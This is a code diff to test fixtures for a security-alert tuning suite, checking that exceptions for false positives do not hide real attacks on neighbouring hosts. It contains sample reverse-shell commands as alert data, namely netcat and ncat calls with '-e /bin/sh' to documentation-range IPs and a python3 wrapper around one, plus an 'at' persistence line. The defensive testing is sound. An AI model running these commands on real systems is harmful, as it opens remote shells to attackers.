@@ -269,7 +269,13 @@ const ATTACKS: Record<string, AlertDoc[]> = {
   ],
   'fp-overbroad-eql': [
     hit(0, 'linux', 'nc', 'nc -e /bin/sh 198.51.100.7 4444', 'apache2'),
-    hit(1, 'linux', 'ncat', 'ncat 203.0.113.9 443 -e /bin/bash', 'bash'),
+    hit(
+      1,
+      'linux',
+      'python3',
+      'python3 -c \'import os; os.system("nc -e /bin/sh 203.0.113.9 443")\'',
+      'apache2'
+    ),
   ],
   'fp-overbroad-esql': [
     hit(0, 'linux', 'at', 'at -f /tmp/.x/persist.sh now + 5 minutes', 'bash'),
@@ -278,57 +284,58 @@ const ATTACKS: Record<string, AlertDoc[]> = {
 };
 
 /**
- * One neighbour of each fixture's noise as [host, user, source ip]: the same host naming, account
- * kind and subnet, but no exact value in common. A wildcard that covers the noise's surroundings
- * hides it, while an exception on the noisy entities does not.
+ * Per fixture, a neighbour of the noise as [host, user, source ip] (the same host naming, account
+ * kind and subnet, but no exact value in common) and an unrelated host that only shares the noisy
+ * host's suffix. A wildcard over the noise's names hides one of them, while an exception on the
+ * noisy entities does not.
  */
-const NEIGHBOURS: Record<string, [string, string, string]> = {
-  'fp-host-exception': ['build-agent-02', 'svc_gitlab', '10.0.4.23'],
-  'fp-overbroad-query': ['web-06', 'svc_orders', '10.1.0.61'],
-  'fp-volume-suppression': ['scan-relay', 'svc_portcheck', '10.9.9.41'],
-  'fp-low-value-risk': ['fleet-f', 'analyst11', '10.2.0.66'],
-  'fp-unfixable-noise': ['any-f', 'svc_sweeper', '10.3.0.58'],
-  'fp-suppression-incapable-rule-type': ['nt-scan-dr', 'svc_assets', '10.7.7.52'],
-  'fp-host-exception-ci': ['ci-runner-08', 'svc_runner', '10.20.1.8'],
-  'fp-host-exception-backup': ['backup-nas-03', 'svc_snapshot', '10.20.2.3'],
-  'fp-host-exception-av': ['sec-scan-12', 'svc_edr', '10.20.3.12'],
-  'fp-host-exception-print': ['print-srv-02', 'svc_print', '10.20.4.2'],
-  'fp-host-exception-mdm': ['mdm-agent-10', 'svc_enroll', '10.20.5.10'],
-  'fp-overbroad-wildcard-cmd': ['app-16', 'svc_app_release', '10.30.0.66'],
-  'fp-overbroad-any-user': ['ws-29', 'j.moreau', '10.31.0.77'],
-  'fp-overbroad-port-range': ['edge-36', 'svc_proxy_edge', '10.32.0.36'],
-  'fp-overbroad-parent-any': ['k8s-46', 'svc_helm', '10.33.0.46'],
-  'fp-overbroad-ext-match': ['file-56', 'svc_dav', '10.34.0.56'],
-  'fp-suppression-healthcheck': ['lb-probe-02', 'svc_uptime', '10.40.0.2'],
-  'fp-suppression-vulnscan': ['vuln-scan-03', 'svc_audit', '10.40.1.3'],
-  'fp-suppression-inventory': ['inv-collect-04', 'svc_cmdb', '10.40.2.4'],
-  'fp-suppression-patchagent': ['patch-agent-05', 'svc_updates', '10.40.3.5'],
-  'fp-suppression-logship': ['log-ship-06', 'svc_forwarder', '10.40.4.6'],
-  'fp-low-value-admin-tools': ['adm-66', 'sysadmin6', '10.50.0.66'],
-  'fp-low-value-devtools': ['dev-76', 'dev6', '10.51.0.76'],
-  'fp-low-value-remote-support': ['sup-86', 'helpdesk6', '10.52.0.86'],
-  'fp-low-value-archive': ['arc-96', 'user6', '10.53.0.96'],
-  'fp-low-value-scripting': ['scr-06', 'analyst12', '10.54.0.6'],
-  'fp-threshold-bruteforce-burst': ['bastion-14', 'svc_release', '10.80.0.14'],
-  'fp-threshold-auditflood': ['loghost-24', 'svc_journal', '10.80.3.24'],
-  'fp-unfixable-telemetry': ['tel-f', 'svc_metricbeat', '10.60.0.6'],
-  'fp-unfixable-agentmesh': ['msh-f', 'svc_envoy', '10.61.0.6'],
-  'fp-unfixable-buildfarm': ['bld-f', 'svc_pip', '10.62.0.6'],
-  'fp-unfixable-imaging': ['img-f', 'svc_deployimg', '10.63.0.6'],
-  'fp-unfixable-mailflow': ['mx-f', 'svc_clamav', '10.64.0.6'],
-  'fp-manual-newterms-dns': ['nt-dns-05', 'svc_resolver', '10.70.0.5'],
-  'fp-manual-newterms-proxy': ['nt-proxy-06', 'svc_cache', '10.70.1.6'],
-  'fp-manual-newterms-vpn': ['nt-vpn-07', 'svc_tunnel', '10.70.2.7'],
-  'fp-manual-newterms-ntp': ['nt-ntp-08', 'svc_time', '10.70.3.8'],
-  'fp-overbroad-eql': ['file-sync-02', 'svc_replica', '10.90.0.2'],
-  'fp-overbroad-esql': ['cfg-check-16', 'svc_drift', '10.91.0.16'],
+const NEIGHBOURS: Record<string, [string, string, string, string]> = {
+  'fp-host-exception': ['build-agent-02', 'svc_gitlab', '10.0.4.23', 'hr-ws-01'],
+  'fp-overbroad-query': ['web-06', 'svc_orders', '10.1.0.61', 'hr-ws-01'],
+  'fp-volume-suppression': ['scan-relay', 'svc_portcheck', '10.9.9.41', 'crm-host'],
+  'fp-low-value-risk': ['fleet-f', 'analyst11', '10.2.0.66', 'hr-ws-a'],
+  'fp-unfixable-noise': ['any-f', 'svc_sweeper', '10.3.0.58', 'hr-ws-a'],
+  'fp-suppression-incapable-rule-type': ['nt-scan-dr', 'svc_assets', '10.7.7.52', 'hr-jump-host'],
+  'fp-host-exception-ci': ['ci-runner-08', 'svc_runner', '10.20.1.8', 'hr-ws-07'],
+  'fp-host-exception-backup': ['backup-nas-03', 'svc_snapshot', '10.20.2.3', 'hr-ws-02'],
+  'fp-host-exception-av': ['sec-scan-12', 'svc_edr', '10.20.3.12', 'hr-ws-11'],
+  'fp-host-exception-print': ['print-srv-02', 'svc_print', '10.20.4.2', 'hr-ws-01'],
+  'fp-host-exception-mdm': ['mdm-agent-08', 'svc_enroll', '10.20.5.10', 'hr-ws-09'],
+  'fp-overbroad-wildcard-cmd': ['app-16', 'svc_app_release', '10.30.0.66', 'hr-ws-11'],
+  'fp-overbroad-any-user': ['ws-29', 'j.moreau', '10.31.0.77', 'hr-ws-21'],
+  'fp-overbroad-port-range': ['edge-36', 'svc_proxy_edge', '10.32.0.36', 'hr-ws-31'],
+  'fp-overbroad-parent-any': ['k8s-46', 'svc_helm', '10.33.0.46', 'hr-ws-41'],
+  'fp-overbroad-ext-match': ['file-56', 'svc_dav', '10.34.0.56', 'hr-ws-51'],
+  'fp-suppression-healthcheck': ['lb-probe-02', 'svc_uptime', '10.40.0.2', 'hr-ws-01'],
+  'fp-suppression-vulnscan': ['vuln-scan-03', 'svc_audit', '10.40.1.3', 'hr-ws-02'],
+  'fp-suppression-inventory': ['inv-collect-04', 'svc_cmdb', '10.40.2.4', 'hr-ws-03'],
+  'fp-suppression-patchagent': ['patch-agent-05', 'svc_updates', '10.40.3.5', 'hr-ws-04'],
+  'fp-suppression-logship': ['log-ship-06', 'svc_forwarder', '10.40.4.6', 'hr-ws-05'],
+  'fp-low-value-admin-tools': ['adm-66', 'sysadmin6', '10.50.0.66', 'hr-ws-61'],
+  'fp-low-value-devtools': ['dev-76', 'dev6', '10.51.0.76', 'hr-ws-71'],
+  'fp-low-value-remote-support': ['sup-86', 'helpdesk6', '10.52.0.86', 'hr-ws-81'],
+  'fp-low-value-archive': ['arc-96', 'user6', '10.53.0.96', 'hr-ws-91'],
+  'fp-low-value-scripting': ['scr-06', 'analyst12', '10.54.0.6', 'hr-ws-01'],
+  'fp-threshold-bruteforce-burst': ['bastion-14', 'svc_release', '10.80.0.14', 'hr-ws-11'],
+  'fp-threshold-auditflood': ['loghost-24', 'svc_journal', '10.80.3.24', 'hr-ws-21'],
+  'fp-unfixable-telemetry': ['tel-f', 'svc_metricbeat', '10.60.0.6', 'hr-ws-a'],
+  'fp-unfixable-agentmesh': ['msh-f', 'svc_envoy', '10.61.0.6', 'hr-ws-a'],
+  'fp-unfixable-buildfarm': ['bld-f', 'svc_pip', '10.62.0.6', 'hr-ws-a'],
+  'fp-unfixable-imaging': ['img-f', 'svc_deployimg', '10.63.0.6', 'hr-ws-a'],
+  'fp-unfixable-mailflow': ['mx-f', 'svc_clamav', '10.64.0.6', 'hr-ws-a'],
+  'fp-manual-newterms-dns': ['nt-dns-05', 'svc_resolver', '10.70.0.5', 'hr-ws-01'],
+  'fp-manual-newterms-proxy': ['nt-proxy-06', 'svc_cache', '10.70.1.6', 'hr-ws-02'],
+  'fp-manual-newterms-vpn': ['nt-vpn-07', 'svc_tunnel', '10.70.2.7', 'hr-ws-03'],
+  'fp-manual-newterms-ntp': ['nt-ntp-08', 'svc_time', '10.70.3.8', 'hr-ws-04'],
+  'fp-overbroad-eql': ['file-sync-02', 'svc_replica', '10.90.0.2', 'hr-ws-01'],
+  'fp-overbroad-esql': ['cfg-check-16', 'svc_drift', '10.91.0.16', 'hr-ws-11'],
 };
 
-/** The first attack of each fixture runs on its neighbour. */
+/** The first attack of each fixture runs on its neighbour, the second on the suffix host. */
 export const ATTACK_ALERTS: Record<string, AlertDoc[]> = Object.fromEntries(
-  Object.entries(ATTACKS).map(([id, [first, ...others]]) => {
-    const [host, user, ip] = NEIGHBOURS[id];
+  Object.entries(ATTACKS).map(([id, [first, second, ...others]]) => {
+    const [host, user, ip, suffixHost] = NEIGHBOURS[id];
     const moved = { ...first, 'host.name': host, 'user.name': user, 'source.ip': ip };
-    return [id, [moved, ...others]];
+    return [id, [moved, { ...second, 'host.name': suffixHost }, ...others]];
   })
 );
